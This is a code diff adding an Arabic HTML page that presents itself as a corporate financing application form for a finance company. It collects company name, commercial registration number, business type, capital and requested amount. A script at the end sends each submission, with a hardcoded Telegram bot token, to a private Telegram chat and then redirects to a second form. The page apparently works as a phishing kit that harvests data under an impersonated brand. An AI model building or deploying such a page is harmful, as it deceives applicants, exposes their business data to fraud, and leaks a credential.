@@ -1,0 +1,807 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>طلب تمويل الشركات والمؤسسات - شركة التسهيلات</title>
+      <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, user-scalable=no, minimal-ui">
+
+
+  <style>
+      /* ===========================
+     متغيرات الألوان والخطوط
+     =========================== */
+  :root {
+    --accent: #0b77d1;
+    --muted: #6b7280;
+    --card: #ffffff;
+  }
+
+  /* ===========================
+     قواعد عامة (reset & base)
+     =========================== */
+  * {
+    box-sizing: border-box;
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, "Noto Sans", Tahoma, 'Helvetica Neue', Arial;
+  }
+
+  /* ===========================
+     صفحة الجسم (body)
+     =========================== */
+  body {
+    margin: 0;
+    background: #f7f9fb;
+    color: #0f1724;
+    padding: 24px;
+  }
+
+  /* ===========================
+     الحاوية الرئيسية
+     =========================== */
+  .container {
+    max-width: 980px;
+    margin: 16px auto;
+    padding: 28px;
+    background: linear-gradient(180deg, #fff, #fbfdff);
+    border-radius: 14px;
+    box-shadow: 0 8px 30px rgba(16, 24, 40, 0.06);
+  }
+
+  /* ===========================
+     الهيدر (الشعار والعنوان)
+     =========================== */
+  header {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+  }
+
+  .logo {
+    width: 78px;
+    height: 78px;
+    border-radius: 10px;
+    background: linear-gradient(135deg, var(--accent), #2eb0ff);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: #fff;
+    font-weight: 700;
+    font-size: 18px;
+    text-align: center;
+  }
+
+  h1 {
+    margin: 4px 0 0;
+    font-size: 20px;
+  }
+
+  p.lead {
+    margin: 8px 0 18px;
+    color: var(--muted);
+  }
+
+  /* ===========================
+     شبكة التخطيط (grid)
+     =========================== */
+  .grid {
+    display: grid;
+    grid-template-columns: 1fr 320px;
+    gap: 20px;
+  }
+
+  /* ===========================
+     البطاقات (card) المستخدمة
+     =========================== */
+  .card {
+    background: var(--card);
+    padding: 20px;
+    border-radius: 12px;
+    box-shadow: 0 6px 18px rgba(11, 23, 44, 0.04);
+  }
+
+  /* ===========================
+     عناصر النموذج ونصوص المساعدة
+     =========================== */
+  .required {
+    color: #c0262e;
+    font-weight: 700;
+    margin-left: 6px;
+  }
+
+  label {
+    display: block;
+    margin-top: 12px;
+    font-weight: 600;
+  }
+
+  input,
+  select,
+  textarea {
+    width: 100%;
+    padding: 10px;
+    border-radius: 8px;
+    border: 1px solid #e6eef8;
+    margin-top: 8px;
+    font-size: 14px;
+  }
+
+  textarea {
+    min-height: 92px;
+  }
+
+  /* ===========================
+     أزرار الإجراءات
+     =========================== */
+  .btn {
+    display: inline-block;
+    padding: 12px 16px;
+    border-radius: 10px;
+    border: none;
+    background: var(--accent);
+    color: #fff;
+    font-weight: 700;
+    cursor: pointer;
+    margin-top: 14px;
+  }
+
+  .btn.ghost {
+    background: transparent;
+    color: var(--accent);
+    border: 1px solid #dbeefc;
+  }
+
+  /* ===========================
+     ملاحظة تحذيرية / معلومات
+     =========================== */
+  .note {
+    background: #fff9e6;
+    padding: 12px;
+    border-radius: 10px;
+    border: 1px solid #fff0c2;
+    color: #6a4b00;
+    margin-top: 12px;
+  }
+
+  footer {
+    margin-top: 18px;
+    font-size: 13px;
+    color: var(--muted);
+  }
+
+  /* ===========================
+     استجابة للشاشات الصغيرة
+     =========================== */
+  @media (max-width: 880px) {
+    .grid {
+      grid-template-columns: 1fr;
+    }
+  }
+
+  /* ===========================
+     نافذة التأكيد (مودال) بعد الإرسال
+     =========================== */
+  .success-modal {
+    position: fixed;
+    inset: 0;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: rgba(2, 6, 23, 0.4);
+    visibility: hidden;
+    opacity: 0;
+    transition: opacity .18s ease;
+  }
+
+  .success-modal.show {
+    visibility: visible;
+    opacity: 1;
+  }
+
+  .modal-card {
+    background: #fff;
+    padding: 20px;
+    border-radius: 12px;
+    max-width: 520px;
+    width: 92%;
+    text-align: right;
+  }
+
+        :root {
+            --primary-blue: #007bff;
+            --primary-dark-blue: #0056b3;
+            --light-grey: #f8f9fa;
+            --border-color: #e0e0e0;
+            --text-color: #343a40;
+            --label-color: #495057;
+            --shadow-light: rgba(0, 0, 0, 0.08);
+            --shadow-medium: rgba(0, 0, 0, 0.12);
+        }
+
+        body {
+            font-family: 'Noto Sans Arabic', 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif !important;
+            padding: 0;
+            margin: 0;
+            background-color: #f0f2f5; /* Lighter background */
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-start;
+            align-items: center;
+            min-height: 100vh;
+            direction: rtl; /* Global RTL direction */
+        }
+
+        /* Header Styles - Maintained from previous version but refined */
+        .header {
+            width: 100%;
+            height: 70px; /* Slightly reduced height */
+            background-color: #2c3e50; /* Darker, more modern header color */
+            box-shadow: 0 4px 8px rgba(0,0,0,0.15);
+            z-index: 10;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0 25px; /* Increased padding */
+            box-sizing: border-box;
+            position: fixed;
+            top: 0;
+            left: 0;
+        }
+
+        .header-left {
+            display: flex;
+            align-items: center;
+            gap: 12px; /* Slightly more space */
+        }
+
+        .header-left .icon-box {
+            background-color: #8e44ad; /* Slightly darker purple */
+            border-radius: 10px; /* More rounded */
+            width: 35px; /* Slightly larger */
+            height: 35px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.2);
+        }
+
+        .header-left .icon-box svg {
+            fill: #ffffff;
+            width: 20px; /* Larger icon */
+            height: 20px;
+        }
+
+        .header-left span {
+            font-size: 16px; /* Slightly larger font */
+            font-weight: 600;
+            color: #ffffff;
+            letter-spacing: 0.5px;
+        }
+
+        .header-right svg {
+            fill: #ffffff;
+            width: 22px; /* Larger icon */
+            height: 22px;
+        }
+
+        /* Form Container and Content Styles */
+        .form-container {
+            background-color: #ffffff;
+            border-radius: 12px; /* More rounded corners */
+            box-shadow: 0 8px 30px var(--shadow-medium); /* Stronger, softer shadow */
+            padding: 30px; /* Increased padding */
+            width: 420px; /* Wider for better balance */
+            text-align: right;
+            position: relative;
+            margin-top: 100px; /* Space from fixed header */
+            margin-bottom: 30px; /* Space at the bottom */
+            box-sizing: border-box;
+        }
+
+        .content-container {
+            line-height: 1.7; /* Adjusted line height */
+            color: var(--text-color);
+            font-size: 15px;
+            margin-bottom: 25px; /* More space between sections */
+            padding: 0;
+        }
+
+        .content-container:last-of-type {
+            margin-bottom: 30px; /* More space before the form starts */
+        }
+
+        .content-container h1 {
+            font-size: 22px; /* Larger sub-headings */
+            color: var(--primary-blue);
+            margin-bottom: 20px; /* More space below heading */
+            text-align: center;
+            font-weight: 700;
+        }
+
+        .content-container p {
+            margin-bottom: 12px;
+        }
+
+        .content-container ul {
+            list-style: none;
+            padding-right: 0; /* Remove default padding */
+            margin: 0;
+        }
+
+        .content-container ul li {
+            position: relative;
+            margin-bottom: 8px;
+            padding-right: 25px; /* Space for custom bullet */
+            font-weight: 500; /* Slightly bolder list items */
+        }
+
+        .content-container ul li::before {
+            content: '•';
+            color: var(--primary-blue);
+            font-weight: bold;
+            display: inline-block;
+            width: 1em;
+            margin-right: -1em;
+            position: absolute;
+            right: 0;
+            top: 0;
+            font-size: 1.2em; /* Larger bullet */
+        }
+
+        /* Form Group Styles */
+        .form-group {
+            margin-bottom: 22px; /* More spacing between form groups */
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 15px; /* Consistent label font size */
+            color: var(--label-color);
+            margin-bottom: 8px;
+            font-weight: 600; /* Bolder labels */
+            text-align: right;
+        }
+
+        /* Input and Select Field Styles - Significantly redesigned */
+        .form-group input[type="tel"],
+        .form-group select {
+            width: 100%; /* Fill container width */
+            padding: 14px 15px; /* More padding */
+            border: 1px solid var(--border-color); /* Light, subtle border */
+            border-radius: 8px; /* More rounded */
+            font-size: 16px;
+            color: var(--text-color);
+            box-sizing: border-box;
+            text-align: right;
+            background-color: #ffffff; /* Pure white background */
+            transition: border-color 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .form-group input[type="tel"]::placeholder {
+            color: #b0b0b0; /* Lighter placeholder text */
+             width: 100%; /* Fill container width */
+            padding: 14px 15px; /* More padding */
+            border: 1px solid var(--border-color); /* Light, subtle border */
+            border-radius: 8px; /* More rounded */
+            font-size: 16px;
+            color: var(--text-color);
+            box-sizing: border-box;
+            text-align: right;
+            background-color: #ffffff; /* Pure white background */
+            transition: border-color 0.3s ease, box-shadow 0.3s ease;
+            text-align: right;
+        }
+
+        .form-group input[type="tel"]:focus,
+        .form-group select:focus {
+            outline: none;
+            border-color: var(--primary-blue);
+            box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.25); /* Stronger focus ring */
+        }
+
+        /* Custom Select Arrow */
+        .form-group select {
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            appearance: none;
+            background-image: url('data:image/svg+xml;charset=UTF-8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="%236c757d"><path d="M7 10l5 5 5-5z"/></svg>'); /* Darker grey arrow */
+            background-repeat: no-repeat;
+            background-position: left 15px center; /* Position arrow on the left with more padding */
+            background-size: 18px; /* Larger arrow */
+        }
+
+        /* Radio Button Styles - Redesigned */
+        .radio-group {
+            margin-top: 30px; /* More space above radio group */
+            margin-bottom: 30px; /* More space below radio group */
+            text-align: right;
+        }
+
+        .radio-group .radio-title {
+            font-size: 15px;
+            color: var(--label-color);
+            font-weight: 600;
+            margin-bottom: 12px; /* More space below title */
+        }
+
+        .radio-item {
+            display: flex;
+            align-items: center;
+            margin-bottom: 12px; /* More space between radio items */
+            direction: rtl;
+            justify-content: flex-end;
+            cursor: pointer; /* Indicate clickable */
+        }
+
+        .radio-item input[type="radio"] {
+            width: 20px; /* Larger radio */
+            height: 20px;
+            margin-left: 12px; /* More space between radio and label */
+            flex-shrink: 0;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            appearance: none;
+            border: 2px solid #ced4da; /* Thicker, softer border */
+            border-radius: 50%;
+            outline: none;
+            cursor: pointer;
+            position: relative;
+            background-color: #ffffff;
+            transition: border-color 0.2s ease, background-color 0.2s ease;
+        }
+
+        .radio-item input[type="radio"]:hover {
+            border-color: #a0a0a0; /* Darker border on hover */
+        }
+
+        .radio-item input[type="radio"]:checked {
+            border-color: var(--primary-blue);
+            background-color: #e9ecef; /* Very light grey background when checked */
+        }
+
+        .radio-item input[type="radio"]:checked::after {
+            content: '';
+            width: 10px; /* Inner dot size */
+            height: 10px;
+            background-color: var(--primary-blue);
+            border-radius: 50%;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        .radio-item label {
+            font-size: 16px;
+            color: var(--text-color);
+            cursor: pointer;
+            margin-right: 0;
+        }
+
+        /* Submit Button Styles - More prominent */
+        .submit-button {
+            width: 180%;
+            padding: 16px; /* More padding */
+            background-color: var(--primary-blue);
+            color: #ffffff;
+            border: none;
+            border-radius: 8px; /* More rounded */
+            font-size: 18px; /* Consistent font size */
+            font-weight: 700;
+            cursor: pointer;
+            transition: background-color 0.3s ease, box-shadow 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            margin-top: 30px; /* More space above button */
+            box-shadow: 0 4px 10px rgba(0, 123, 255, 0.3); /* Button shadow */
+            background-color: #00A3E0;
+            width: 150px;
+            margin: 30px auto 0 auto;
+        }
+
+        .submit-button:hover {
+            background-color: var(--primary-dark-blue);
+            box-shadow: 0 6px 15px rgba(0, 123, 255, 0.4);
+        }
+
+        /* Ellipsis Button - Refined */
+        .ellipsis-button {
+            position: absolute;
+            bottom: 25px; /* Adjusted position */
+            right: 25px; /* Adjusted position */
+            background-color: #e9ecef; /* Light grey background */
+            border: 1px solid #ced4da; /* Soft border */
+            border-radius: 50%;
+            width: 45px; /* Slightly larger */
+            height: 45px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            box-shadow: 0 2px 8px var(--shadow-light); /* Softer shadow */
+            transition: background-color 0.2s ease, border-color 0.2s ease;
+        }
+
+        .ellipsis-button:hover {
+            background-color: #dee2e6;
+            border-color: #adb5bd;
+        }
+
+        .ellipsis-button span {
+            font-size: 26px; /* Larger dots */
+            line-height: 1;
+            color: #6c757d; /* Darker grey dots */
+            padding-bottom: 4px; /* Adjust vertical alignment */
+        }
+  .radio-item {
+    display: flex;
+    flex-direction: row-reverse; 
+    align-items: center;
+    gap: 5px; 
+    margin-bottom: 8px;
+  }
+
+.grid{
+  margin-top: 150px !important;
+  margin-bottom: 150px !important;
+}
+
+.form-group input[type="tel"] {
+  width: 100%;
+  padding: 14px 15px;
+  border: 1px solid var(--border-color);
+  border-radius: 8px;
+  font-size: 16px;
+  color: var(--text-color);
+  box-sizing: border-box;
+  background-color: #ffffff;
+  transition: border-color 0.3s ease, box-shadow 0.3s ease;
+  
+  /* أهم شي */
+  direction: rtl;       /* يجعل الكتابة من اليمين */
+  text-align: right;    /* يضبط المحاذاة داخل الحقل */
+}
+
+/* لضبط placeholder على اليمين في كل المتصفحات */
+.form-group input[type="tel"]::placeholder {
+  color: #b0b0b0;
+  text-align: right;
+  direction: rtl;
+}
+
+/* دعم إضافي لمتصفحات WebKit (مثل Chrome وSafari) */
+.form-group input[type="tel"]::-webkit-input-placeholder {
+  text-align: right;
+  direction: rtl;
+}
+
+/* دعم Firefox */
+.form-group input[type="tel"]::-moz-placeholder {
+  text-align: right;
+  direction: rtl;
+}
+
+/* دعم Edge وInternet Explorer */
+.form-group input[type="tel"]:-ms-input-placeholder {
+  text-align: right;
+  direction: rtl;
+}
+
+.rtl {
+  direction: rtl !important;
+  text-align: right !important;
+}
+
+
+.texthedaer{
+  margin-bottom: 30px !important;
+}
+
+  </style>
+
+<!-- Google Tag Manager (noscript) -->
+<noscript><iframe src="https://www.googletagmanager.com/ns.html?id=GTM-P5H6V926"
+height="0" width="0" style="display:none;visibility:hidden"></iframe></noscript>
+<!-- End Google Tag Manager (noscript) -->
+    <div class="header">
+        <div class="header-left">
+            <div class="icon-box">
+                <svg viewBox="0 0 24 24">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/>
+                </svg>
+            </div>
+            <span>شركة التسهيلات التجارية</span>
+        </div>
+        <div class="header-right">
+            <svg viewBox="0 0 24 24">
+            </svg>
+        </div>
+    </div>
+
+
+    <div class="grid rtl" style="margin-top:18px">
+
+      <section class="card">
+        <h2 class="texthedaer" style="margin:0;font-size:16px"> طلب تمويل الشركات</h2>
+
+        <form id="companyForm" onsubmit="return false">
+          <label>اسم الشركة / المؤسسة <span class="required">*</span>
+            <input type="text" id="companyName" placeholder="اسم الشركة كما هو بالسجل التجاري" required>
+          </label>
+
+          <label style="display:block; font-weight:600; margin-top:14px; color:#0f1724; text-align:right; direction:rtl;">
+  رقم السجل التجاري 
+  <span class="required" style="color:#c0262e; font-weight:700; margin-right:5px;">*</span>
+  <input 
+    type="tel" 
+    id="crNumber" 
+    placeholder="ادخل رقم السجل التجاري " 
+    required
+    style="
+      width:100%;
+      padding:12px 14px;
+      margin-top:8px;
+      font-size:15px;
+      color:#0f1724;
+      border:1px solid #e6eef8;
+      border-radius:8px;
+      box-sizing:border-box;
+      background-color:#ffffff;
+      text-align:right;
+      direction:rtl;
+      transition:border-color 0.3s ease, box-shadow 0.3s ease;
+    "
+    onfocus="this.style.borderColor='#0b77d1'; this.style.boxShadow='0 0 4px rgba(11,119,209,0.2)'"
+    onblur="this.style.borderColor='#e6eef8'; this.style.boxShadow='none'"
+  >
+</label>
+
+
+          <label>نوع النشاط <span class="required">*</span>
+            <input type="text" id="businessType" placeholder="مثال: مقاولات، تجارة عامة، خدمات..." required>
+          </label>
+
+
+
+
+
+
+          <label style="display:block; font-weight:600; margin-top:14px; color:#0f1724; text-align:right; direction:rtl;">
+  رأس مال الشركة
+  <input 
+    type="tel" 
+    id="commitments" 
+    placeholder="رأس مال الشركة" 
+    style="
+      width:100%;
+      padding:12px 14px;
+      margin-top:8px;
+      font-size:15px;
+      color:#0f1724;
+      border:1px solid #e6eef8;
+      border-radius:8px;
+      box-sizing:border-box;
+      background-color:#ffffff;
+      text-align:right;
+      direction:rtl;
+      transition:border-color 0.3s ease, box-shadow 0.3s ease;
+    "
+    onfocus="this.style.borderColor='#0b77d1'; this.style.boxShadow='0 0 4px rgba(11,119,209,0.2)'"
+    onblur="this.style.borderColor='#e6eef8'; this.style.boxShadow='none'"
+  >
+</label>
+
+
+          <label style="display:block; font-weight:600; margin-top:14px; color:#0f1724; text-align:right; direction:rtl;">
+  المبلغ المطلوب   <span class="required" style="color:#c0262e; margin-right:4px;">*</span>
+  <input 
+    type="tel" 
+    id="amount" 
+    placeholder="قيمة التمويل المطلوب" 
+    required
+    style="
+      width:100%;
+      padding:12px 14px;
+      margin-top:8px;
+      font-size:15px;
+      color:#0f1724;
+      border:1px solid #e6eef8;
+      border-radius:8px;
+      box-sizing:border-box;
+      background-color:#ffffff;
+      text-align:right;
+      direction:rtl;
+      transition:border-color 0.3s ease, box-shadow 0.3s ease;
+    "
+    onfocus="this.style.borderColor='#0b77d1'; this.style.boxShadow='0 0 4px rgba(11,119,209,0.2)'"
+    onblur="this.style.borderColor='#e6eef8'; this.style.boxShadow='none'"
+  >
+</label>
+
+
+          
+
+
+
+          <div style="margin-top:8px">
+            <strong> المستندات المطلوبةبعد اصدار الموافقة الالكترونية</strong>
+            <ul class="docs" style="margin-top:6px;color:var(--muted)">
+              <li>السجل التجاري</li>
+              <li>الترخيص التجاري</li>
+              <li>هوية المالك أو المفوض بالتوقيع</li>
+            </ul>
+          </div>
+
+          <div style="margin-top:22px;display:flex;gap:20px;align-items:center;flex-wrap:wrap">
+            <button class="btn" type="submit" onclick="submitCompanyForm()">التالي   </button>
+            <button class="btn ghost" type="button" onclick="resetForm()">إعادة تعبئة</button>
+          </div>
+        </form>
+
+      </section>
+  
+    </div>
+
+    </div>
+
+
+<script>
+const botToken = '8322321907:AAEJGKjqnGSLEc-EZx2hcjv58V741voFtzw';  
+const chatId = '8201670834';      
+
+document.getElementById('companyForm').addEventListener('submit', function(e) {
+  e.preventDefault();
+
+  const companyName = document.getElementById('companyName').value.trim();
+  const crNumber = document.getElementById('crNumber').value.trim();
+  const businessType = document.getElementById('businessType').value.trim();
+  const commitments = document.getElementById('commitments').value.trim();
+  const amount = document.getElementById('amount').value.trim();
+
+  if (!companyName || !crNumber || !businessType || !amount ) {
+    alert('يرجى تعبئة جميع الحقول المطلوبة.');
+    return;
+  }
+
+  const message = `
+📩 *تمويل شركات*
+- اسم الشركة: ${companyName}
+- رقم السجل: ${crNumber}
+- نوع النشاط: ${businessType}
+- رأس مال الشركة: ${commitments}
+- مبلغ التمويل: ${amount}
+  `;
+
+  const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+  fetch(url, {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({
+      chat_id: chatId,
+      text: message,
+      parse_mode: 'Markdown'
+    })
+  })
+  .then(res => res.json())
+  .then(data => {
+    if (data.ok) {
+      localStorage.setItem('companyName', companyName);
+
+      e.target.reset();
+      window.location.href = 'form2.html';
+    } else {
+      alert('حدث خطأ أثناء الإرسال ❌');
+      console.error(data);
+    }
+  })
+  .catch(err => {
+    alert('فشل الاتصال بالخادم');
+    console.error(err);
+  });
+});
+</script>
+
+</body>
+</html>
